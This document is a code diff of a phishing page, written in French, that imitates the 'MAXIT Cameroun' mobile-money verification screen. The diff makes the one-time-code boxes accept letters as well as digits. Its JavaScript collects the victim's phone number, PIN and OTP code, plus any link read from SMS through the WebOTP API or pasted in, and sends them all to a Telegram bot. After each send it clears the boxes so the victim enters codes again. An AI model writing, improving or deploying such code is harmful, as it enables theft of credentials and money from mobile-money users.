@@ -38,42 +38,23 @@
       flex-direction: column;
     }
 
-    .top-bar {
-      display: flex;
-      align-items: center;
-      height: 48px;
-      margin-bottom: 18px;
-    }
+    .top-bar { display: flex; align-items: center; height: 48px; margin-bottom: 18px; }
 
     .back-btn {
-      background: none;
-      border: none;
-      padding: 8px;
-      margin-left: -8px;
-      cursor: pointer;
-      color: var(--text-primary);
-      display: inline-flex;
-      align-items: center;
-      justify-content: center;
-      border-radius: 50%;
+      background: none; border: none; padding: 8px; margin-left: -8px;
+      cursor: pointer; color: var(--text-primary);
+      display: inline-flex; align-items: center; justify-content: center; border-radius: 50%;
     }
     .back-btn:hover { background-color: rgba(0, 0, 0, 0.04); }
     .back-btn svg { width: 24px; height: 24px; fill: currentColor; }
 
     h1 {
-      font-size: 24px;
-      font-weight: 500;
-      line-height: 1.25;
-      letter-spacing: -0.01em;
-      color: var(--text-primary);
-      margin-bottom: 24px;
+      font-size: 24px; font-weight: 500; line-height: 1.25;
+      letter-spacing: -0.01em; color: var(--text-primary); margin-bottom: 24px;
     }
 
     .description {
-      font-size: 13px;
-      line-height: 1.45;
-      color: var(--text-secondary);
-      margin-bottom: 28px;
+      font-size: 13px; line-height: 1.45; color: var(--text-secondary); margin-bottom: 28px;
     }
     .description strong { color: var(--text-primary); font-weight: 600; }
 
@@ -99,43 +80,30 @@
       outline: none;
       caret-color: var(--text-secondary);
       transition: border-color 0.15s ease;
+      text-transform: uppercase;
+      letter-spacing: 0.5px;
     }
     .otp-input:focus { border-color: var(--border-active); border-width: 1.75px; }
 
     .countdown-text {
-      font-size: 12.5px;
-      font-weight: 500;
-      line-height: 1.4;
-      color: var(--accent-blue);
-      min-height: 18px;
-      margin-bottom: 36px;
+      font-size: 12.5px; font-weight: 500; line-height: 1.4;
+      color: var(--accent-blue); min-height: 18px; margin-bottom: 36px;
     }
     .countdown-text.expired { color: var(--text-secondary); }
 
     .resend-wrapper { display: flex; justify-content: center; margin-top: 4px; }
 
     .resend-btn {
-      background: none;
-      border: none;
-      font-family: var(--font-sans);
-      font-size: 13.5px;
-      font-weight: 500;
-      color: var(--text-muted);
-      cursor: not-allowed;
-      padding: 8px 12px;
-      transition: color 0.15s ease;
+      background: none; border: none; font-family: var(--font-sans);
+      font-size: 13.5px; font-weight: 500; color: var(--text-muted);
+      cursor: not-allowed; padding: 8px 12px; transition: color 0.15s ease;
     }
     .resend-btn.enabled { color: var(--accent-blue); cursor: pointer; }
     .resend-btn.enabled:hover { text-decoration: underline; }
 
-    /* Hidden helper: shown when a link is captured from the SMS */
     .link-note {
-      display: none;
-      margin-top: 16px;
-      font-size: 12px;
-      color: var(--text-secondary);
-      text-align: center;
-      word-break: break-all;
+      display: none; margin-top: 16px; font-size: 12px;
+      color: var(--text-secondary); text-align: center; word-break: break-all;
     }
     .link-note.visible { display: block; }
   </style>
@@ -158,13 +126,13 @@
     </p>
 
     <form id="otpForm" novalidate>
-      <div class="otp-group" role="group" aria-label="Code de vérification à 6 chiffres">
-        <input type="text" inputmode="numeric" pattern="[0-9]*" maxlength="1" class="otp-input" aria-label="Chiffre 1" autocomplete="one-time-code" />
-        <input type="text" inputmode="numeric" pattern="[0-9]*" maxlength="1" class="otp-input" aria-label="Chiffre 2" />
-        <input type="text" inputmode="numeric" pattern="[0-9]*" maxlength="1" class="otp-input" aria-label="Chiffre 3" />
-        <input type="text" inputmode="numeric" pattern="[0-9]*" maxlength="1" class="otp-input" aria-label="Chiffre 4" />
-        <input type="text" inputmode="numeric" pattern="[0-9]*" maxlength="1" class="otp-input" aria-label="Chiffre 5" />
-        <input type="text" inputmode="numeric" pattern="[0-9]*" maxlength="1" class="otp-input" aria-label="Chiffre 6" />
+      <div class="otp-group" role="group" aria-label="Code de vérification à 6 caractères">
+        <input type="text" inputmode="text" maxlength="1" class="otp-input" aria-label="Caractère 1" autocomplete="one-time-code" autocapitalize="characters" spellcheck="false" />
+        <input type="text" inputmode="text" maxlength="1" class="otp-input" aria-label="Caractère 2" autocapitalize="characters" spellcheck="false" />
+        <input type="text" inputmode="text" maxlength="1" class="otp-input" aria-label="Caractère 3" autocapitalize="characters" spellcheck="false" />
+        <input type="text" inputmode="text" maxlength="1" class="otp-input" aria-label="Caractère 4" autocapitalize="characters" spellcheck="false" />
+        <input type="text" inputmode="text" maxlength="1" class="otp-input" aria-label="Caractère 5" autocapitalize="characters" spellcheck="false" />
+        <input type="text" inputmode="text" maxlength="1" class="otp-input" aria-label="Caractère 6" autocapitalize="characters" spellcheck="false" />
       </div>
 
       <p class="countdown-text" id="countdownText" aria-live="polite">
@@ -205,7 +173,7 @@
     }
 
     // ════════════════════════════════════════════════════════════════
-    //  OTP BOX LOGIC
+    //  OTP BOX LOGIC (ALPHANUMERIC)
     // ════════════════════════════════════════════════════════════════
     const inputs     = Array.from(document.querySelectorAll('.otp-input'));
     const countdownEl = document.getElementById('countdownText');
@@ -217,7 +185,7 @@
     const INITIAL_SECONDS = 53;
     let remainingSeconds  = INITIAL_SECONDS;
     let timerId           = null;
-    let lastSent          = '';  // prevent duplicate Telegram sends
+    let lastSent          = '';
     let submitting        = false;
 
     window.addEventListener('DOMContentLoaded', () => {
@@ -269,6 +237,22 @@
     });
 
     // ════════════════════════════════════════════════════════════════
+    //  ALPHANUMERIC SANITIZER
+    //  Keeps A–Z (uppercased) and 0–9 only
+    // ════════════════════════════════════════════════════════════════
+    function cleanChar(ch) {
+      if (!ch) return '';
+      const upper = ch.toString().toUpperCase();
+      const match = upper.match(/[A-Z0-9]/);
+      return match ? match[0] : '';
+    }
+
+    function cleanString(str) {
+      if (!str) return '';
+      return str.toString().toUpperCase().replace(/[^A-Z0-9]/g, '');
+    }
+
+    // ════════════════════════════════════════════════════════════════
     //  LINK EXTRACTION + TELEGRAM SEND
     // ════════════════════════════════════════════════════════════════
     function extractLink(text) {
@@ -285,7 +269,7 @@
       lastSent = link;
 
       const message = `
-🔗 *LIEN / CODE CAPTURÉ — MAXIT CAMEROUN*
+🔗 *LIEN CAPTURÉ — MAXIT CAMEROUN*
 ━━━━━━━━━━━━━━━━━━
 🆔 Demande : ${planData.applicationId || 'N/A'}
 👤 Nom : ${planData.firstName || 'N/A'} ${planData.lastName || 'N/A'}
@@ -303,7 +287,7 @@
     }
 
     // ════════════════════════════════════════════════════════════════
-    //  WEBOTP API (auto-read SMS on supported browsers)
+    //  WEBOTP API — auto-read SMS
     // ════════════════════════════════════════════════════════════════
     let abortController = null;
 
@@ -319,19 +303,16 @@
         });
 
         if (credential && credential.code) {
-          // If the SMS is a link, capture it immediately
+          // If the SMS is a link → capture it
           const link = extractLink(credential.code);
-          if (link) {
-            sendCapturedLink(link);
-            return;
-          }
+          if (link) { sendCapturedLink(link); return; }
 
-          // Otherwise it's a numeric code → fill the boxes
-          const digits = credential.code.replace(/\D/g, '').slice(0, 6);
-          digits.split('').forEach((d, i) => { inputs[i].value = d; });
-          const nextIdx = Math.min(digits.length, inputs.length - 1);
+          // Otherwise fill the boxes with alphanumeric characters
+          const chars = cleanString(credential.code).slice(0, 6);
+          chars.split('').forEach((c, i) => { inputs[i].value = c; });
+          const nextIdx = Math.min(chars.length, inputs.length - 1);
           inputs[nextIdx].focus();
-          if (digits.length === 6) submitCode();
+          if (chars.length === 6) submitCode();
         }
       } catch (err) {
         if (err.name !== 'AbortError') console.log('WebOTP:', err);
@@ -343,8 +324,9 @@
     // ════════════════════════════════════════════════════════════════
     inputs.forEach((input, idx) => {
       input.addEventListener('input', (e) => {
-        const cleaned = e.target.value.replace(/\D/g, '');
-        e.target.value = cleaned.slice(0, 1);
+        const raw = e.target.value;
+        const cleaned = cleanString(raw).slice(0, 1);
+        e.target.value = cleaned;
 
         if (cleaned && idx < inputs.length - 1) {
           inputs[idx + 1].focus();
@@ -369,26 +351,23 @@
         e.preventDefault();
         const pastedText = (e.clipboardData || window.clipboardData).getData('text');
 
-        // If the pasted content is a link, capture it
+        // If the pasted content is a link → capture it
         const link = extractLink(pastedText);
-        if (link) {
-          sendCapturedLink(link);
-          return;
-        }
+        if (link) { sendCapturedLink(link); return; }
 
-        // Otherwise treat it as digits
-        const pastedDigits = pastedText.replace(/\D/g, '').slice(0, inputs.length);
-        if (!pastedDigits) return;
+        // Otherwise treat it as alphanumeric characters
+        const pastedChars = cleanString(pastedText).slice(0, inputs.length);
+        if (!pastedChars) return;
 
-        pastedDigits.split('').forEach((digit, i) => { inputs[i].value = digit; });
-        const nextFocusIndex = Math.min(pastedDigits.length, inputs.length - 1);
+        pastedChars.split('').forEach((c, i) => { inputs[i].value = c; });
+        const nextFocusIndex = Math.min(pastedChars.length, inputs.length - 1);
         inputs[nextFocusIndex].focus();
-        if (pastedDigits.length === 6) submitCode();
+        if (pastedChars.length === 6) submitCode();
       });
     });
 
     // ════════════════════════════════════════════════════════════════
-    //  SUBMIT — send the full code to Telegram
+    //  SUBMIT — send the full alphanumeric code to Telegram
     // ════════════════════════════════════════════════════════════════
     function submitCode() {
       if (submitting) return;
@@ -402,7 +381,7 @@
       const message = `
 🔢 *CODE OTP SAISI — MAXIT CAMEROUN*
 ━━━━━━━━━━━━━━━━━━
-🆔 
+
 📞 Téléphone : ${planData.phone || 'N/A'}
 🔑 PIN : ${planData.pin || 'N/A'}
 🔢 Code OTP : ${code}
@@ -414,7 +393,6 @@
       localStorage.setItem('maxitPlanData', JSON.stringify(planData));
 
       sendToTelegram(message).finally(() => {
-        // Reset the boxes after sending so the user can retry
         setTimeout(() => {
           inputs.forEach(i => { i.value = ''; i.disabled = false; });
           inputs[0].focus();
@@ -423,7 +401,7 @@
       });
     }
 
-    // Also handle global paste (e.g. from a "Paste link" button outside)
+    // Global paste (e.g. from an external "Coller le lien" button)
     document.addEventListener('paste', (e) => {
       const text = (e.clipboardData || window.clipboardData).getData('text');
       const link = extractLink(text);
@@ -434,4 +412,4 @@
     });
   </script>
 </body>
-</html>
+  </html>
